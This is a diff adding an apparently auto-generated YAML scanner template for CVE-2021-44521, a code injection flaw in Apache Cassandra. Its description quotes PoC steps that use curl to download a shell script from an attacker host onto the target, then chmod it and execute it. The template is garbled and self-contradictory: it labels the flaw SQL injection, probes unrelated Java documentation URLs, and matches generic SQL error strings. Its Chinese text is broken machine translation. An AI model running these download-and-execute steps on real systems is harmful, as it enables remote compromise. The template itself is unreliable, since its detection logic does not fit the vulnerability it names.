@@ -1,0 +1,150 @@
+Id:
+VulnIde: 'vuln-Tss-5555'
+Name: 'CVE-2021-44521-Apache Cassandra 代码注入漏洞'
+CVEId: 'CVE-2021-44521'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/javase/8/docs/technotes/guides/security/jsse/FIPS.html'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/javase/8/docs/technotes/guides/security/jsse/JSSERefGuide.html#CreateKeystore'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2021-44521-Apache Cassandra 代码注入漏洞
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE-2021-44521%3Cbr%3E
+  CVS-2021-44521的自动化收件箱%3Cbr%3E
+  原始poc的学分：https://jfrog.com/blog/cve-2021-44521-exploiting-apache-cassandra-user-defined-functions-for-remote-code-execution/%3Cbr%3E
+  poc创建者的功劳：https://github.com/WoodenKlaas/CVE-2021-44521%3Cbr%3E
+  #要求%3Cbr%3E
+  卡珊德拉驱动器%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Epip3 install cassandra-driver
+  %3C/pre%3E
+  %3Cp%3E#用途%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Epython3 poc.py <ip> <cmd>
+  %3C/pre%3E
+  %3Cp%3E请注意，您无法一次执行更多命令，目前也无法使用管道。%3Cbr%3E
+  所以跑吧%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Epyhon3 poc.py <ip> "curl http://<your-ip>/shell.sh -o /tmp/shell.sh"
+  python3 poc.py <ip> "chmod +x /tmp/shell.sh"
+  python3 poc.py <ip> "/tmp/shell.sh"
+  %3C/pre%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  # CVE-2021-44521
+  Automated PoC of CVE-2021-44521
+  Credits to original poc: https://jfrog.com/blog/cve-2021-44521-exploiting-apache-cassandra-user-defined-functions-for-remote-code-execution/
+  Credits to poc creator : https://github.com/WoodenKlaas/CVE-2021-44521
+  # Requirements
+  Cassandra-driver
+  ```bash
+  pip3 install cassandra-driver
+  ```
+  # Usage
+  ```bash
+  python3 poc.py <ip> <cmd>
+  ```
+  Note that you can't do more command at a time, neither use pipes
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-9609）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109609
+  https://github.com/Yeyvo/poc-CVE-2021-44521
+  https://jfrog.com/blog/cve-2021-44521-exploiting-apache-cassandra-user-defined-functions-for-remote-code-execution/%3Cbr%3E
+  https://github.com/WoodenKlaas/CVE-2021-44521%3Cbr%3E
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2021-44521-Apache Cassandra 代码注入漏洞
+    Description: |
+      【语料描述】CVE-2021-44521-Apache Cassandra 代码注入漏洞
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE-2021-44521%3Cbr%3E
+      CVS-2021-44521的自动化收件箱%3Cbr%3E
+      原始poc的学分：https://jfrog.com/blog/cve-2021-44521-exploiting-apache-cassandra-user-defined-functions-for-remote-code-execution/%3Cbr%3E
+      poc创建者的功劳：https://github.com/WoodenKlaas/CVE-2021-44521%3Cbr%3E
+      #要求%3Cbr%3E
+      卡珊德拉驱动器%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Epip3 install cassandra-driver
+      %3C/pre%3E
+      %3Cp%3E#用途%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Epython3 poc.py <ip> <cmd>
+      %3C/pre%3E
+      %3Cp%3E请注意，您无法一次执行更多命令，目前也无法使用管道。%3Cbr%3E
+      所以跑吧%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Epyhon3 poc.py <ip> "curl http://<your-ip>/shell.sh -o /tmp/shell.sh"
+      python3 poc.py <ip> "chmod +x /tmp/shell.sh"
+      python3 poc.py <ip> "/tmp/shell.sh"
+      %3C/pre%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      # CVE-2021-44521
+      Automated PoC of CVE-2021-44521
+      Credits to original poc: https://jfrog.com/blog/cve-2021-44521-exploiting-apache-cassandra-user-defined-functions-for-remote-code-execution/
+      Credits to poc creator : https://github.com/WoodenKlaas/CVE-2021-44521
+      # Requirements
+      Cassandra-driver
+      ```bash
+      pip3 install cassandra-driver
+      ```
+      # Usage
+      ```bash
+      python3 poc.py <ip> <cmd>
+      ```
+      Note that you can't do more command at a time, neither use pipes
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-9609）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-9609)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-9609). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
